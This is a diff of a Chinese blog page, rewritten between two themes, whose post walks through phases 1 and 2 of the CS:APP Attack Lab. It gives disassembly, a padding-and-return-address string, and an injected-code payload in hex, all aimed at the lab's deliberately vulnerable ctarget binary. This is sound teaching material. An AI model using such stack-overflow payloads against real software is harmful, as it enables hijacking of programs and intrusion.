@@ -1,417 +1,159 @@
-<!DOCTYPE html>
-<html lang="zh-cn">
-<head>
-  <meta charset="utf-8">
-  <meta http-equiv="X-UA-Compatible" content="IE=edge,chrome=1">
-  <title>Attack Lab 一二题题解 - Bigshans&#39; Blog</title>
-  <meta name="renderer" content="webkit" />
-<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1"/>
-
-<meta http-equiv="Cache-Control" content="no-transform" />
-<meta http-equiv="Cache-Control" content="no-siteapp" />
-
-<meta name="theme-color" content="#f8f5ec" />
-<meta name="msapplication-navbutton-color" content="#f8f5ec">
-<meta name="apple-mobile-web-app-capable" content="yes">
-<meta name="apple-mobile-web-app-status-bar-style" content="#f8f5ec">
-
-
-<meta name="author" content="bigshans" />
+<!doctype html>
+<html lang="zh-CN">
+  <head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Attack Lab 一二题题解 · Bigshans&#39; Blog</title>
 <meta name="description" content="最近看深入理解计算机系统的视频，对他们的 Attack Lab 非常感兴趣，于是就找到程序做了一下，感觉还是蛮有意思的。代码和程序需要在 cmu 的网站上下载。下载后解压就可以开始做题了。
-" /><meta name="keywords" content="Hugo, theme, even" />
+">
+<meta name="author" content="bigshans">
+<meta name="generator" content="Hugo 0.174.0-DEV">
+<link rel="canonical" href="https://bigshans.github.io/post/attack-lab%E4%B8%80%E4%BA%8C%E9%A2%98%E9%A2%98%E8%A7%A3/">
+<link rel="icon" type="image/svg+xml" href="/favicon.svg">
+<link rel="sitemap" type="application/xml" href="/sitemap.xml">
+<script>
+  (function () {
+    try {
+      var t = localStorage.getItem("theme");
+      if (t === "dark" || t === "light") document.documentElement.dataset.theme = t;
+    } catch (e) {}
+  })();
+</script>
+<link rel="stylesheet" href="/css/main.min.30db214a9c1f1a1442e2d7bacaec3047d762a8b029ccc6e06ea8f027dfe291c0.css" integrity="sha256-MNshSpwfGhRC4te6yuwwR9diqLApzMbgbqjwJ9/ikcA="><meta property="og:url" content="https://bigshans.github.io/post/attack-lab%E4%B8%80%E4%BA%8C%E9%A2%98%E9%A2%98%E8%A7%A3/">
+	<meta property="og:site_name" content="Bigshans&#39; Blog">
+	<meta property="og:title" content="Attack Lab 一二题题解">
+	<meta property="og:description" content="最近看深入理解计算机系统的视频，对他们的 Attack Lab 非常感兴趣，于是就找到程序做了一下，感觉还是蛮有意思的。代码和程序需要在 cmu 的网站上下载。下载后解压就可以开始做题了。">
+	<meta property="og:locale" content="zh_CN">
+	<meta property="og:type" content="article">
+		<meta property="article:section" content="post">
+		<meta property="article:published_time" content="2023-03-12T22:15:45+08:00">
+		<meta property="article:modified_time" content="2023-03-12T22:15:45+08:00">
+		<meta property="article:tag" content="深入理解计算机系统">
+		<meta property="article:tag" content="堆栈溢出">
 
-
-
-
-
-
-
-
-<meta name="generator" content="Hugo 0.144.0-DEV with theme even" />
-
-
-<link rel="canonical" href="https://bigshans.github.io/post/attack-lab%E4%B8%80%E4%BA%8C%E9%A2%98%E9%A2%98%E8%A7%A3/" />
-<link rel="apple-touch-icon" sizes="180x180" href="/apple-touch-icon.png">
-<link rel="icon" type="image/png" sizes="32x32" href="/favicon-32x32.png">
-<link rel="icon" type="image/png" sizes="16x16" href="/favicon-16x16.png">
-<link rel="manifest" href="/manifest.json">
-<link rel="mask-icon" href="/safari-pinned-tab.svg" color="#5bbad5">
-
-
-
-<link href="/sass/main.min.c6ef2387d361fb46f5dea2b762bc4248f3cc8e9c9911aa02e607139e1187f247.css" rel="stylesheet">
-<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fancyapps/fancybox@3.1.20/dist/jquery.fancybox.min.css" integrity="sha256-7TyXnr2YU040zfSP+rEcz29ggW4j56/ujTPwjMzyqFY=" crossorigin="anonymous">
-<link rel="stylesheet" href="/css/custom.css">
-
-
-
-
-
-<meta property="og:url" content="https://bigshans.github.io/post/attack-lab%E4%B8%80%E4%BA%8C%E9%A2%98%E9%A2%98%E8%A7%A3/">
-  <meta property="og:site_name" content="Bigshans&#39; Blog">
-  <meta property="og:title" content="Attack Lab 一二题题解">
-  <meta property="og:description" content="最近看深入理解计算机系统的视频，对他们的 Attack Lab 非常感兴趣，于是就找到程序做了一下，感觉还是蛮有意思的。代码和程序需要在 cmu 的网站上下载。下载后解压就可以开始做题了。">
-  <meta property="og:locale" content="en">
-  <meta property="og:type" content="article">
-    <meta property="article:section" content="post">
-    <meta property="article:published_time" content="2023-03-12T22:15:45+08:00">
-    <meta property="article:modified_time" content="2023-03-12T22:15:45+08:00">
-    <meta property="article:tag" content="深入理解计算机系统">
-    <meta property="article:tag" content="堆栈溢出">
-
-  <meta itemprop="name" content="Attack Lab 一二题题解">
-  <meta itemprop="description" content="最近看深入理解计算机系统的视频，对他们的 Attack Lab 非常感兴趣，于是就找到程序做了一下，感觉还是蛮有意思的。代码和程序需要在 cmu 的网站上下载。下载后解压就可以开始做题了。">
-  <meta itemprop="datePublished" content="2023-03-12T22:15:45+08:00">
-  <meta itemprop="dateModified" content="2023-03-12T22:15:45+08:00">
-  <meta itemprop="wordCount" content="1001">
-  <meta itemprop="keywords" content="深入理解计算机系统,堆栈溢出">
-  <meta name="twitter:card" content="summary">
-  <meta name="twitter:title" content="Attack Lab 一二题题解">
-  <meta name="twitter:description" content="最近看深入理解计算机系统的视频，对他们的 Attack Lab 非常感兴趣，于是就找到程序做了一下，感觉还是蛮有意思的。代码和程序需要在 cmu 的网站上下载。下载后解压就可以开始做题了。">
-
-
-
-<!--[if lte IE 9]>
-  <script src="https://cdnjs.cloudflare.com/ajax/libs/classlist/1.1.20170427/classList.min.js"></script>
-<![endif]-->
-
-<!--[if lt IE 9]>
-  <script src="https://cdn.jsdelivr.net/npm/html5shiv@3.7.3/dist/html5shiv.min.js"></script>
-  <script src="https://cdn.jsdelivr.net/npm/respond.js@1.4.2/dest/respond.min.js"></script>
-<![endif]-->
-
-
-
-<script type="text/javascript" src="/js/filled.js"></script>
+	<meta name="twitter:card" content="summary">
+	<meta name="twitter:title" content="Attack Lab 一二题题解">
+	<meta name="twitter:description" content="最近看深入理解计算机系统的视频，对他们的 Attack Lab 非常感兴趣，于是就找到程序做了一下，感觉还是蛮有意思的。代码和程序需要在 cmu 的网站上下载。下载后解压就可以开始做题了。">
 
 </head>
-<body>
-  <div id="mobile-navbar" class="mobile-navbar">
-  <div class="mobile-header-logo">
-    <a href="/" class="logo">Bigshans</a>
+  <body>
+    <a class="skip-link" href="#main">跳到正文</a><header class="site-header">
+  <div class="wrap header-inner">
+    <a class="brand" href="/" aria-label="Bigshans&#39; Blog">Bigshans</a>
+    <nav class="site-nav" aria-label="主导航">
+      <a href="/">首页</a>
+      <a href="/post/">归档</a>
+      <a href="/tags/">标签</a>
+    </nav>
+    <button class="theme-toggle" type="button" title="切换深浅色" aria-label="切换深浅色" hidden>
+      <svg class="icon-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+        <path d="M21 12.8A9 9 0 1 1 11.2 3a7 7 0 0 0 9.8 9.8Z"/>
+      </svg>
+      <svg class="icon-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+        <circle cx="12" cy="12" r="4"/>
+        <path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/>
+      </svg>
+    </button>
   </div>
-  <div class="mobile-navbar-icon">
-    <span></span>
-    <span></span>
-    <span></span>
-  </div>
-</div>
-<nav id="mobile-menu" class="mobile-menu slideout-menu">
-  <ul class="mobile-menu-list">
-    <a href="/">
-        <li class="mobile-menu-item fa">
-          
-            <i class="fa-home"></i>
-          
-
-          首页
-        </li>
-      </a><a href="/post/">
-        <li class="mobile-menu-item fa">
-          
-            <i class="fa-archives"></i>
-          
-
-          归档
-        </li>
-      </a><a href="/tags/">
-        <li class="mobile-menu-item fa">
-          
-            <i class="fa-tags"></i>
-          
-
-          标签
-        </li>
-      </a><a href="/categories/">
-        <li class="mobile-menu-item fa">
-          
-            <i class="fa-categories"></i>
-          
-
-          分类
-        </li>
-      </a>
-  </ul>
-
-  
-
-
-</nav>
-
-  <div class="container" id="mobile-panel">
-    <header id="header" class="header">
-        <div class="logo-wrapper">
-  <a href="/" class="logo">Bigshans</a>
-</div>
-
-
-
-
-
-<nav class="site-navbar">
-  <ul id="menu" class="menu">
-    <li class="menu-item">
-        <span class="fa">
-          
-            <i class="fa-home"></i>
-          
-        </span>
-        <a class="menu-item-link" href="/">首页</a>
-      </li><li class="menu-item">
-        <span class="fa">
-          
-            <i class="fa-archives"></i>
-          
-        </span>
-        <a class="menu-item-link" href="/post/">归档</a>
-      </li><li class="menu-item">
-        <span class="fa">
-          
-            <i class="fa-tags"></i>
-          
-        </span>
-        <a class="menu-item-link" href="/tags/">标签</a>
-      </li><li class="menu-item">
-        <span class="fa">
-          
-            <i class="fa-categories"></i>
-          
-        </span>
-        <a class="menu-item-link" href="/categories/">分类</a>
-      </li>
-  </ul>
-</nav>
-
-    </header>
-
-    <main id="main" class="main">
-      <div class="content-wrapper">
-        <div id="content" class="content">
-          <article class="post">
-    
+</header>
+<main id="main">
+      <div class="wrap">
+  <article class="post">
     <header class="post-header">
-      <h1 class="post-title">Attack Lab 一二题题解</h1>
-
+      <div class="post-kicker">
+        <a href="/categories/%E7%BC%96%E7%A8%8B%E9%9A%8F%E7%AC%94/">编程随笔</a>
+      </div>
+      <h1>Attack Lab 一二题题解</h1>
       <div class="post-meta">
-        <span class="post-time"> 2023-03-12 </span>
-        <div class="post-category">
-            <a href="/categories/%E7%BC%96%E7%A8%8B%E9%9A%8F%E7%AC%94/"> 编程随笔 </a>
-            </div>
-          <span class="more-meta"> 约 1001 字 </span>
-          <span class="more-meta"> 预计阅读 2 分钟 </span>
-        
+        <span>2023-03-12</span>
+        <span>1001 字</span>
+        <span>3 分钟</span>
       </div>
     </header>
 
-    <div class="post-toc" id="post-toc">
-  <h2 class="post-toc-title">文章目录</h2>
-  <div class="post-toc-content"><nav id="TableOfContents">
-  <ul>
-    <li>
-      <ul>
-        <li><a href="#第一题">第一题</a></li>
-        <li><a href="#第二题">第二题</a></li>
-      </ul>
-    </li>
-  </ul>
-</nav></div>
-</div>
-
-    <div class="post-content">
-      
-
-<p>最近看深入理解计算机系统的视频，对他们的 Attack Lab
-非常感兴趣，于是就找到程序做了一下，感觉还是蛮有意思的。代码和程序需要在
-<a href="http://csapp.cs.cmu.edu/3e/target1.tar">cmu</a>
-的网站上下载。下载后解压就可以开始做题了。</p>
+    <div class="prose">
+      <p>最近看深入理解计算机系统的视频，对他们的 Attack Lab 非常感兴趣，于是就找到程序做了一下，感觉还是蛮有意思的。代码和程序需要在 <a href="http://csapp.cs.cmu.edu/3e/target1.tar">cmu</a> 的网站上下载。下载后解压就可以开始做题了。</p>
 <h2 id="第一题">第一题</h2>
-<p>第一题说明了程序里有个存在堆栈溢出的程序 <code>getbuf</code>
-，我们的目的就是利用 <code>getbuf</code> 溢出代码并跳转到函数
-<code>touch1()</code> 上。</p>
+<p>第一题说明了程序里有个存在堆栈溢出的程序 <code>getbuf</code> ，我们的目的就是利用 <code>getbuf</code> 溢出代码并跳转到函数 <code>touch1()</code> 上。</p>
 <p>本题基本展示了堆栈溢出攻击最基本的形式。</p>
-<p>首先我们使用 <code>objdump -d ctarget &gt;c.txt</code> 将 disassem
-的代码保存到 <code>c.txt</code> 里方便我们查看。</p>
+<p>首先我们使用 <code>objdump -d ctarget &gt;c.txt</code> 将 disassem 的代码保存到 <code>c.txt</code> 里方便我们查看。</p>
 <p>我们首先查找 <code>getbuf</code> 函数的位置，大概是这样的：</p>
-<pre><code>00000000004017a8 &lt;getbuf&gt;:
-  4017a8:   48 83 ec 28             sub    $0x28,%rsp
-  4017ac:   48 89 e7                mov    %rsp,%rdi
-  4017af:   e8 8c 02 00 00          call   401a40 &lt;Gets&gt;
-  4017b4:   b8 01 00 00 00          mov    $0x1,%eax
-  4017b9:   48 83 c4 28             add    $0x28,%rsp
-  4017bd:   c3                      ret
-  4017be:   90                      nop
-  4017bf:   90                      nop</code></pre>
-<p>代码的意思是，在栈上开辟了一个 40 字节的空间给字符串，并调用
-<code>gets()</code> 方法写入到栈上。函数完成后，将回退 40 字节，并调用
-<code>ret</code> 回到原函数。</p>
-<p>首先，<code>ret</code>
-回退地址是保存在当前函数栈之前的，只要我们覆盖了函数栈之前的回退地址，我们就可以跳转到我们想执行的函数上去。</p>
-<p>我们首先要获取 <code>touch1()</code> 的地址，可以直接在
-<code>c.txt</code> 里搜索，当然，它就在 <code>getbuf</code> 下面。</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">00000000004017a8 &lt;getbuf&gt;:
+</span></span><span class="line"><span class="cl">  4017a8:	48 83 ec 28          	sub    $0x28,%rsp
+</span></span><span class="line"><span class="cl">  4017ac:	48 89 e7             	mov    %rsp,%rdi
+</span></span><span class="line"><span class="cl">  4017af:	e8 8c 02 00 00       	call   401a40 &lt;Gets&gt;
+</span></span><span class="line"><span class="cl">  4017b4:	b8 01 00 00 00       	mov    $0x1,%eax
+</span></span><span class="line"><span class="cl">  4017b9:	48 83 c4 28          	add    $0x28,%rsp
+</span></span><span class="line"><span class="cl">  4017bd:	c3                   	ret
+</span></span><span class="line"><span class="cl">  4017be:	90                   	nop
+</span></span><span class="line"><span class="cl">  4017bf:	90                   	nop
+</span></span></code></pre></div><p>代码的意思是，在栈上开辟了一个 40 字节的空间给字符串，并调用 <code>gets()</code> 方法写入到栈上。函数完成后，将回退 40 字节，并调用 <code>ret</code> 回到原函数。</p>
+<p>首先，<code>ret</code> 回退地址是保存在当前函数栈之前的，只要我们覆盖了函数栈之前的回退地址，我们就可以跳转到我们想执行的函数上去。</p>
+<p>我们首先要获取 <code>touch1()</code> 的地址，可以直接在 <code>c.txt</code> 里搜索，当然，它就在 <code>getbuf</code> 下面。</p>
 <p>我们构造一下我们的攻击字符串。</p>
-<pre><code>00 00 00 00 00 00 00 00
-00 00 00 00 00 00 00 00
-00 00 00 00 00 00 00 00
-00 00 00 00 00 00 00 00
-00 00 00 00 00 00 00 00
-c0 17 40 00 00 00 00 00</code></pre>
-<p>由于栈空间是低位到高位排布，所以地址也要重新调整一下顺序。前面五行随便什么数字都行，但最后一行必须是地址。</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">00 00 00 00 00 00 00 00
+</span></span><span class="line"><span class="cl">00 00 00 00 00 00 00 00
+</span></span><span class="line"><span class="cl">00 00 00 00 00 00 00 00
+</span></span><span class="line"><span class="cl">00 00 00 00 00 00 00 00
+</span></span><span class="line"><span class="cl">00 00 00 00 00 00 00 00
+</span></span><span class="line"><span class="cl">c0 17 40 00 00 00 00 00
+</span></span></code></pre></div><p>由于栈空间是低位到高位排布，所以地址也要重新调整一下顺序。前面五行随便什么数字都行，但最后一行必须是地址。</p>
 <p>执行：</p>
-<pre class="shell"><code>./hex2raw &lt;phase.txt | ./ctarget -q</code></pre>
-<p>结果 PASS 了。</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl">./hex2raw &lt;phase.txt <span class="p">|</span> ./ctarget -q
+</span></span></code></pre></div><p>结果 PASS 了。</p>
 <h2 id="第二题">第二题</h2>
-<p>第二题我们要跳转到 <code>touch2()</code> 上，但 <code>touch2()</code>
-是带有参数的，我们不能直接跳转过去。需要首先跳转到我们自己的函数上去，然后再在我们函数上完成参数设置，再跳回去。</p>
-<p>这里我们首先要获取 <code>rsp</code>
-寄存器里存储的字符串地址，这里我们需要借助 gdb 。</p>
-<p>用 gdb 打开 ctarget
-（<code>gdb --args ctarget -q</code>），打上断点（<code>break getbuf</code>），然后运行至断点（<code>run</code>），查看寄存器（<code>info registers rsp</code>）即可。</p>
+<p>第二题我们要跳转到 <code>touch2()</code> 上，但 <code>touch2()</code> 是带有参数的，我们不能直接跳转过去。需要首先跳转到我们自己的函数上去，然后再在我们函数上完成参数设置，再跳回去。</p>
+<p>这里我们首先要获取 <code>rsp</code> 寄存器里存储的字符串地址，这里我们需要借助 gdb 。</p>
+<p>用 gdb 打开 ctarget （<code>gdb --args ctarget -q</code>），打上断点（<code>break getbuf</code>），然后运行至断点（<code>run</code>），查看寄存器（<code>info registers rsp</code>）即可。</p>
 <p>记录下此时的值，这个值减去 <code>0x28</code> 就是我们需要的地址。</p>
 <p>然后我们构造一下我们的恶意代码：</p>
-<pre class="assembly"><code>pushq $0x4017ec
-mov $0x59b997fa,%rdi
-retq</code></pre>
-<p>第一行是推入 <code>touch2()</code> 的地址到堆栈， <code>rsp</code>
-指针就发生了变动，此时我们 <code>retq</code> 就会跳转到
-<code>tocuh2()</code>
-。第二句就是将参数传递给参数寄存器。我们编译该段代码
-<code>gcc -c phase2.s</code> ，获得 <code>phase2.o</code> 文件，使用
-<code>objdump</code> 查看该文件。</p>
-<pre><code>0000000000000000 &lt;.text&gt;:
-   0:   68 ec 17 40 00          push   $0x4017ec
-   5:   48 c7 c7 fa 97 b9 59    mov    $0x59b997fa,%rdi
-   c:   c3                      ret</code></pre>
-<p>由此我们构建我们的 payload 。</p>
-<pre><code>68 ec 17 40 00 48 c7 c7
-fa 97 b9 59 c3 00 00 00
-00 00 00 00 00 00 00 00
-00 00 00 00 00 00 00 00
-00 00 00 00 00 00 00 00
-78 dc 61 55 00 00 00 00</code></pre>
-<p>需要注意的是，栈空间是从高到低增长的，但代码空间是低到高增长的。因此，之前将
-<code>rsp</code> 减去 <code>0x28</code>
-，就是为了获取最低处的地址，由于代码段和栈空间增长方式不一样，所以我们的攻击代码也要对着写。</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">pushq $0x4017ec
+</span></span><span class="line"><span class="cl">mov $0x59b997fa,%rdi
+</span></span><span class="line"><span class="cl">retq
+</span></span></code></pre></div><p>第一行是推入 <code>touch2()</code> 的地址到堆栈， <code>rsp</code> 指针就发生了变动，此时我们 <code>retq</code> 就会跳转到 <code>tocuh2()</code> 。第二句就是将参数传递给参数寄存器。我们编译该段代码 <code>gcc -c phase2.s</code> ，获得 <code>phase2.o</code> 文件，使用 <code>objdump</code> 查看该文件。</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">0000000000000000 &lt;.text&gt;:
+</span></span><span class="line"><span class="cl">   0:   68 ec 17 40 00          push   $0x4017ec
+</span></span><span class="line"><span class="cl">   5:   48 c7 c7 fa 97 b9 59    mov    $0x59b997fa,%rdi
+</span></span><span class="line"><span class="cl">   c:   c3                      ret
+</span></span></code></pre></div><p>由此我们构建我们的 payload 。</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">68 ec 17 40 00 48 c7 c7
+</span></span><span class="line"><span class="cl">fa 97 b9 59 c3 00 00 00
+</span></span><span class="line"><span class="cl">00 00 00 00 00 00 00 00
+</span></span><span class="line"><span class="cl">00 00 00 00 00 00 00 00
+</span></span><span class="line"><span class="cl">00 00 00 00 00 00 00 00
+</span></span><span class="line"><span class="cl">78 dc 61 55 00 00 00 00
+</span></span></code></pre></div><p>需要注意的是，栈空间是从高到低增长的，但代码空间是低到高增长的。因此，之前将 <code>rsp</code> 减去 <code>0x28</code> ，就是为了获取最低处的地址，由于代码段和栈空间增长方式不一样，所以我们的攻击代码也要对着写。</p>
 <p>后面的题目有机会再写。</p>
 
-
-
     </div>
-
-    <div class="post-copyright">
-  <p class="copyright-item">
-    <span class="item-title">文章作者</span>
-    <span class="item-content">bigshans</span>
-  </p>
-  <p class="copyright-item">
-    <span class="item-title">上次更新</span>
-    <span class="item-content">
-        2023-03-12
-        
-    </span>
-  </p>
-  
-  
-</div>
-<footer class="post-footer">
-      <div class="post-tags">
-          <a href="/tags/%E6%B7%B1%E5%85%A5%E7%90%86%E8%A7%A3%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%B3%BB%E7%BB%9F/">深入理解计算机系统</a>
-          <a href="/tags/%E5%A0%86%E6%A0%88%E6%BA%A2%E5%87%BA/">堆栈溢出</a>
-          </div>
-      <nav class="post-nav">
-        <a class="prev" href="/post/dont-optimize-requirements-too-early/">
-            <i class="iconfont icon-left"></i>
-            <span class="prev-text nav-default">不要过早地优化需求</span>
-            <span class="prev-text nav-mobile">上一篇</span>
-          </a>
-        <a class="next" href="/post/open-link-in-lazada-app/">
-            <span class="next-text nav-default">在 Lazada App 里面打开链接</span>
-            <span class="next-text nav-mobile">下一篇</span>
-            <i class="iconfont icon-right"></i>
-          </a>
+    <footer class="post-footer">
+      <ul class="tag-list">
+        <li><a href="/tags/%E6%B7%B1%E5%85%A5%E7%90%86%E8%A7%A3%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%B3%BB%E7%BB%9F/"># 深入理解计算机系统</a></li>
+        <li><a href="/tags/%E5%A0%86%E6%A0%88%E6%BA%A2%E5%87%BA/"># 堆栈溢出</a></li>
+      </ul>
+      <nav class="post-nav" aria-label="相邻文章">
+        <a class="prev" href="/post/open-link-in-lazada-app/">
+          <span class="nav-label">← 上一篇</span>
+          <span class="nav-title">在 Lazada App 里面打开链接</span>
+        </a>
+        <a class="next" href="/post/dont-optimize-requirements-too-early/">
+          <span class="nav-label">下一篇 →</span>
+          <span class="nav-title">不要过早地优化需求</span>
+        </a>
       </nav>
     </footer>
   </article>
-  <div style="display: flex; align-items: center; justify-content: center;">
-    <a rel="license" href="https://creativecommons.org/licenses/by-nc-sa/4.0/"><img alt="Creative Commons License" style="border-width:0" src="https://i.creativecommons.org/l/by-nc-sa/4.0/88x31.png" /></a>
-  <div style="font-size: 12px; margin-left: 10px">
-    This work is licensed under a <a rel="license" href="https://creativecommons.org/licenses/by-nc-sa/4.0/">Creative Commons Attribution-NonCommercial-ShareAlike 4.0 International License</a>.
-  </div>
-  </div>
-        </div>
-        
-
-  
-
-  
-
-      </div>
-    </main>
-
-    <footer id="footer" class="footer">
-      <div class="social-links">
-      <a href="https://github.com/bigshans" class="iconfont icon-github" title="github"></a>
-  
 </div>
-
-<div class="copyright">
-  <span class="power-by">
-    由 <a class="hexo-link" href="https://gohugo.io">Hugo</a> 强力驱动
-  </span>
-  <span class="division">|</span>
-  <span class="theme-info">
-    主题 - 
-    <a class="theme-link" href="https://github.com/olOwOlo/hugo-theme-even">Even</a>
-  </span>
-
-  
-
-  <span class="copyright-year">
-    &copy; 
-    2020 - 
-    2026<span class="heart"><i class="iconfont icon-heart"></i></span><span>bigshans</span>
-  </span>
-</div>
-
-<script src="https://unpkg.com/mermaid@8.14.0/dist/mermaid.min.js"></script>
-<script>
-  
-  Array.from(document.getElementsByClassName("language-mermaid")).forEach(
-    (el) => {
-      el.parentElement.outerHTML = `<div class="mermaid">${el.innerText}</div>`;
-    }
-  );
-</script>
-
-
-    </footer>
-
-    <div class="back-to-top" id="back-to-top">
-      <i class="iconfont icon-up"></i>
-    </div>
+    </main><footer class="site-footer">
+  <div class="wrap footer-inner">
+    <span>
+      © 2020–2026 bigshans
+    </span>
+    <span class="footer-links">
+      <a href="/index.xml" target="_blank" rel="noopener">RSS</a>
+      <a href="https://github.com/bigshans" target="_blank" rel="noopener">GitHub</a>
+    </span>
   </div>
-  <script src="/lib/highlight/highlight.pack.js?v=20171001"></script>
-  <script src="https://cdn.jsdelivr.net/npm/jquery@3.2.1/dist/jquery.min.js" integrity="sha256-hwg4gsxgFZhOsEEamdOYGBf13FyQuiTwlAQgxVSNgt4=" crossorigin="anonymous"></script>
-  <script src="https://cdn.jsdelivr.net/npm/slideout@1.0.1/dist/slideout.min.js" integrity="sha256-t+zJ/g8/KXIJMjSVQdnibt4dlaDxc9zXr/9oNPeWqdg=" crossorigin="anonymous"></script>
-  <script src="https://cdn.jsdelivr.net/npm/@fancyapps/fancybox@3.1.20/dist/jquery.fancybox.min.js" integrity="sha256-XVLffZaxoWfGUEbdzuLi7pwaUJv1cecsQJQqGLe7axY=" crossorigin="anonymous"></script>
-
-
-
-<script type="text/javascript" src="/js/main.min.b5a8aa8f71d32d3f405f9a3a804592336bdca77c13ae1791f287c8a8e5a9faf9.js"></script>
-  <script type="text/javascript">
-    window.MathJax = {
-      tex: {
-        inlineMath: [['$','$'], ['\\(','\\)']],
-        }
-    };
-  </script>
-  <script async src="https://cdn.jsdelivr.net/npm/mathjax@3.0.5/es5/tex-mml-chtml.js" integrity="sha256-HGLuEfFcsUJGhvB8cQ8nr0gai9EucOOaIxFw7qxmd+w=" crossorigin="anonymous"></script>
-
-
-
-
-
-
-
-
-</body>
+</footer>
+<script src="/js/main.min.71433f7a9d422ccc0802c12021a1656c68ebfed2f12d43c32e1d4d1dd5734ac1.js" integrity="sha256-cUM/ep1CLMwIAsEgIaFlbGjr/tLxLUPDLh1NHdVzSsE=" defer></script>
+  </body>
 </html>
